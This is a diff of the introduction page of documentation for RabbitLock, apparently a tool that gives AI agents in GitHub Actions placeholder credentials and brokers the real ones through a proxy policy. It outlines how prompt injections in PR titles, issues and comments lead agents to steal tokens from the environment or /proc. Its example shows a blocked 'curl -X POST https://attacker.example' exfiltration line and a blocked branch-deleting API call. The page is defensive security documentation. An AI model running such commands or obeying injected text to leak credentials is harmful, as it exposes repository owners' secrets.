@@ -1,53 +1,62 @@
 ---
 title: Introduction
-description: One credential policy for every coding agent. Where each key may go, which uses need your approval, and a receipt of every use.
+description: Secrets your AI agents can use but can't steal. Starting with AI agents in GitHub Actions.
 ---
 
-Coding agents run real commands (`curl`, `git push`, test suites, deploy scripts) with real credentials, and they read text they can't fully trust: issues, web pages, package READMEs. A token sitting in the agent's environment is one prompt injection, one `env` dump or one log line away from leaking. And each agent platform handles credentials its own way, or not at all.
+AI agents in CI read text that anyone can write: PR titles, issue bodies, comments, files in a pull request. A prompt injection in any of them can make the agent look for credentials and send them out. Published attacks on agents in GitHub Actions read the token from the environment or `/proc`, sent it to an attacker's server, or posted it back through GitHub itself.
 
-RabbitLock is **one policy** for all of them: which hosts each key may reach, and which uses need your **approval**. Every use leaves a **receipt**. The agent only ever holds **placeholders**.
+An egress allowlist can't stop the last one, because github.com has to be allowed. Only one thing does: **the agent never holds the real value.**
 
-Today RabbitLock enforces the policy with its own local proxy, which swaps in the real credential only on outbound HTTPS requests to allowed hosts. Applying the same policy through each platform's built-in credential features is on the [roadmap](/roadmap).
+RabbitLock runs the agent as an isolated user that holds only **placeholders**. The real value is added on the wire, and only to requests your **policy** allows: this host, this method, this path. Every other connection is blocked by the kernel or by RabbitLock's proxy. Every decision leaves a signed **receipt** in the job summary.
 
-```bash
-rabbitlock run -- claude
+```yaml
+- uses: actions/checkout@v4
+  with:
+    persist-credentials: false
+- uses: rabbitlock/rabbitlock/agent-guard@main
+  env:
+    GITHUB_TOKEN: ${{ github.token }}
+    ANTHROPIC_API_KEY: ${{ secrets.ANTHROPIC_API_KEY }}
+  with:
+    command: claude -p "Triage the new issue with gh api (REST)" --allowedTools "Bash(gh api:*)"
 ```
 
 ```text
-# inside the agent's shell
+# inside the agent
 $ echo $GITHUB_TOKEN
-rl_ph_GITHUB_TOKEN_9f3c…e71a          ← worthless on its own
+rl_ph_GITHUB_TOKEN_9f3c…e71a              ← worthless on its own
 
-$ curl -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user
-200 OK                                 ← real token injected by RabbitLock
+$ gh api repos/$GITHUB_REPOSITORY          ← allowed: real token added on the wire
+$ curl -X POST https://attacker.example    ← 403: host not allowed
+$ gh api -X DELETE repos/$GITHUB_REPOSITORY/git/refs/heads/main
+                                           ← 403: method not allowed for GITHUB_TOKEN
 ```
 
 ## What you get
 
-- **No real values in the agent.** The environment, context window, transcripts and logs only ever contain per-session placeholders.
-- **Per-secret host allowlists.** A token for `api.github.com` is never sent anywhere else.
-- **Human approval for the secrets that matter.** An OS dialog appears on first use, or on every use.
-- **Receipts.** Which secret, which host, which request, and the outcome. Never the value.
-- **An agent sandbox.** The agent can't read your keys or rewrite its own policy.
-- **No code changes.** It works with anything that honours standard proxy settings: curl, git, Node, Python, and the agents and MCP servers built on them.
+- **No real values in the agent.** Its environment, git config and `gh` only ever hold per-run placeholders.
+- **Per-request rules.** Each secret has allowed hosts, and optionally allowed methods and paths. `GITHUB_TOKEN` can read the repo and comment, but not push or delete.
+- **Placeholders swapped only in headers** by default. An agent that pastes the placeholder into a PR comment publishes a worthless string.
+- **Kernel-level isolation in CI.** The agent runs as a separate user with no sudo, and its network only reaches RabbitLock.
+- **Response scrubbing.** If an allowed API echoes a real value back, the agent sees the placeholder.
+- **Signed receipts.** Every allowed and blocked request, hash-chained and signed, in the job summary and as an artifact.
 
 <Callout type="warn" title="What it does not do">
-RabbitLock controls **where** a token can go, not **what** it can do there. An agent with an allowed GitHub token can still do anything that token permits on GitHub. Use narrowly scoped tokens. See [Limits](/reference/limits).
+RabbitLock controls **which requests** get a secret, not what an allowed request does. If the policy lets `GITHUB_TOKEN` post comments, an injected agent can post comments. Keep the workflow's `permissions:` and the policy narrow. See [Limits](/reference/limits).
 </Callout>
 
 ## Choose your path
 
 <Cards>
-  <Card title="Individual" href="/quickstart" description="Free and open source. Your agents, your keys, on your machine. Five minutes, or let your agent set it up." />
-  <Card title="Team" href="/guides/teams" description="Share encrypted secrets and one policy with teammates through git. Signed receipts and team approvals are on the roadmap." />
-  <Card title="Enterprise" href="https://rabbitlock.com/plans" description="Org-wide policy, central evidence, keys from your vault or KMS, SSO. In development: talk to us." />
+  <Card title="GitHub Actions" href="/quickstart" description="Guard an AI agent in a workflow in five minutes. Linux runners." />
+  <Card title="On your laptop" href="/quickstart#on-your-laptop" description="The same engine for local agents: rabbitlock run -- claude. Secrets stored encrypted on your machine." />
 </Cards>
 
 ## Next steps
 
 <Cards>
-  <Card title="Quickstart" href="/quickstart" description="Install, store a secret and run your agent in five minutes." />
-  <Card title="How it works" href="/concepts/how-it-works" description="Placeholders, the proxy, and the six outcomes of every request." />
-  <Card title="Claude Code guide" href="/guides/claude-code" description="Run Claude Code with brokered credentials and its sandbox locked down." />
+  <Card title="GitHub Actions guide" href="/guides/github-actions" description="The workflow, the policy, receipts, and common errors." />
+  <Card title="How CI isolation works" href="/concepts/ci-isolation" description="The agent user, the firewall, the environment allowlist and scrubbing." />
+  <Card title="Policy file" href="/reference/policy" description="Hosts, methods, paths, where placeholders are swapped, and egress." />
   <Card title="Security" href="/security" description="What is protected, what is up to you, and what is not covered." />
 </Cards>
